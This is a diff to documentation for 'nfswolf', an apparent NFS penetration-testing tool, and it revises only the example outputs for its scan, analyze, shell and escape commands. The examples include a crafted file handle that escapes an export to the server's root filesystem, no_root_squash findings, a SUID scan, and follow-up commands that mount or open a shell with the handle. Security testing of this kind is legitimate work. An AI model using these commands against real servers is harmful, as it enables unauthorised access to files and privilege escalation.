@@ -32,11 +32,11 @@ nfswolf scan 10.0.0.1
 
     ```
     [*] Scanning 1 host(s)...
-    ╭──────────┬──────────────┬──────────┬───────┬──────────┬───────┬──────────┬───────────┬───────────────────┬─────────╮
-    │ IP       │ RPC Port 111 │ NFS Port │ NFSv3 │ v3 Expts │ NFSv4 │ v4 Expts │ OS        │ Mount Port        │ Clients │
-    ├──────────┼──────────────┼──────────┼───────┼──────────┼───────┼──────────┼───────────┼───────────────────┼─────────┤
-    │ 10.0.0.1 │ open         │ 2049/tcp │ yes   │ 3        │ yes   │ 3+       │ Linux 5.x │ 20048/tcp (v1,v3) │ 2       │
-    ╰──────────┴──────────────┴──────────┴───────┴──────────┴───────┴──────────┴───────────┴───────────────────┴─────────╯
+    ╭──────────┬──────────────┬──────────┬───────┬────────────┬───────┬────────────┬────────────┬───────────────────┬─────────╮
+    │ IP       │ RPC Port 111 │ NFS Port │ NFSv3 │ v3 Exports │ NFSv4 │ v4 Exports │ OS         │ Mount Port        │ Clients │
+    ├──────────┼──────────────┼──────────┼───────┼────────────┼───────┼────────────┼────────────┼───────────────────┼─────────┤
+    │ 10.0.0.1 │ open         │ 2049/tcp │ yes   │ 3          │ yes   │ 3+         │ Linux/Ext4 │ 20048/tcp (v1,v3) │ 2       │
+    ╰──────────┴──────────────┴──────────┴───────┴────────────┴───────┴────────────┴────────────┴───────────────────┴─────────╯
 
     10.0.0.1
       RPC services:
@@ -78,13 +78,16 @@ nfswolf analyze 10.0.0.1 --allow-write
 ??? example "Example output"
 
     ```
+    [*] Analyzing 10.0.0.1...
+
     +===================================+
     |  NFS Security Analysis: 10.0.0.1  |
     +===================================+
 
-      OS:  Linux 5.x  |  NFS:  v3, v4
-      Impl:  Linux knfsd (GARBAGE_ARGS on null-name LOOKUP)
+      OS:  Linux/Ext4  |  NFS:  NFSv3, NFSv4
+      Impl:  Linux knfsd (null-filename -> GARBAGE_ARGS)
       Timestamp:  2025-06-12T09:41:07Z
+      Write probes:  run (test file created and removed as uid 0 and uid 99999)
 
       Exports  -------------------------------------------------
     ╭──────────────┬─────────────────┬──────────┬────────────────────────┬─────────────────────╮
@@ -104,15 +107,16 @@ nfswolf analyze 10.0.0.1 --allow-write
       Findings: 2 critical, 4 high, 1 medium, 3 low/info
 
       [CRITICAL]  /srv/nfs  F-2.1  Export escape possible -- filesystem root accessible via crafted handle
-        Evidence: constructed ext4 root handle (inode 2) accepted; GETATTR returned a directory
+        Evidence: method=inode 2 gen=0 (ext2/3/4, JFS), inode=2, fs_type=Ext4, confidence=70%
       [CRITICAL]  /srv/nfs  F-4.1  no_root_squash detected  --  uid=0 credentials not remapped
-        Evidence: probe file created as uid=0 is owned by uid 0
+        Evidence: probe_file owned by uid=0
       [HIGH]      /srv/nfs  F-1.1  Export uses AUTH_SYS only (no Kerberos)
       [HIGH]      /srv/nfs  F-7.1  Export accessible to all hosts (world-accessible export)
       [HIGH]      /var/backups  F-7.1  Export accessible to all hosts (world-accessible export)
       ... 5 more findings ...
 
-    # rerun: nfswolf analyze 10.0.0.1
+    [*] Completed in 2.31s  --  10 finding(s)
+    # rerun: nfswolf analyze 10.0.0.1 --allow-write
     ```
 
 The analyzer detects 43 of the 62 documented security findings, across identity attacks, access control bypasses, network exposures, privilege escalation vectors, information disclosures, and configuration weaknesses. Of the rest, the three denial-of-service findings are out of scope and 16 are documented for manual testing. Each finding references the specific RFC section or kernel behavior that makes it exploitable.
@@ -155,7 +159,7 @@ nfswolf shell 10.0.0.1:/srv/nfs
     saved 24576 bytes -> ./index.html  sha256:a1b2c3d4...
 
     nfswolf@10.0.0.1:/webapp uid=1000 gid=1000> whoami
-    uid=1000  gid=1000  hostname=localhost
+    uid=1000  gid=1000  groups=1000  hostname=localhost
 
     nfswolf@10.0.0.1:/webapp uid=1000 gid=1000> suid-scan
     [*] scanning for SUID/SGID binaries...
@@ -199,6 +203,7 @@ nfswolf escape 10.0.0.1:/srv/nfs
 
     ```
     [*] Escaping 10.0.0.1 (comprehensive)
+    [*] 1 export(s) discovered
     [*] 3 unique seed handle(s) acquired
     [*] 1214 candidates constructed (deduped from 1630)
     [*] 2 tree-top(s) confirmed
@@ -211,7 +216,7 @@ nfswolf escape 10.0.0.1:/srv/nfs
       Tree-tops confirmed: 2 (filtered 1 known export boundaries)
 
       Results:
-        [OS-ESCAPE]  inode 2 gen=0 (ext2/3/4, JFS)  via MOUNT v3 /srv/nfs   [v3 v2 v4]  no_root_squash,rw
+        [OS-ESCAPE]  inode 2 gen=0 (ext2/3/4, JFS)  via MOUNT v3 /srv/nfs   [v3 v2 v4]  uid=1000  no_root_squash,rw
              handle: 01000700020000020000000001000000000000006ea718660ea71866
              ext4 inode 2 gen-based handle; ...
              rootfs dirs: bin, boot, dev, etc, proc, sys, usr, var (score: 70)
@@ -219,8 +224,8 @@ nfswolf escape 10.0.0.1:/srv/nfs
       1 handle(s) found from 3 seeds. 1 confirmed server rootfs.
 
       Next steps: Copy the handle above and use it with:
-        nfswolf shell 10.0.0.1 --handle 01000700020000020000000001000000000000006ea718660ea71866
-        nfswolf mount 10.0.0.1 /mnt/escape --handle 01000700020000020000000001000000000000006ea718660ea71866
+        nfswolf shell 10.0.0.1 --handle 01000700020000020000000001000000000000006ea718660ea71866 --uid 1000 --gid 1000
+        nfswolf mount 10.0.0.1 --handle 01000700020000020000000001000000000000006ea718660ea71866 --uid 1000 --gid 1000 /mnt/escape
 
     # rerun: nfswolf escape 10.0.0.1:/srv/nfs
     ```
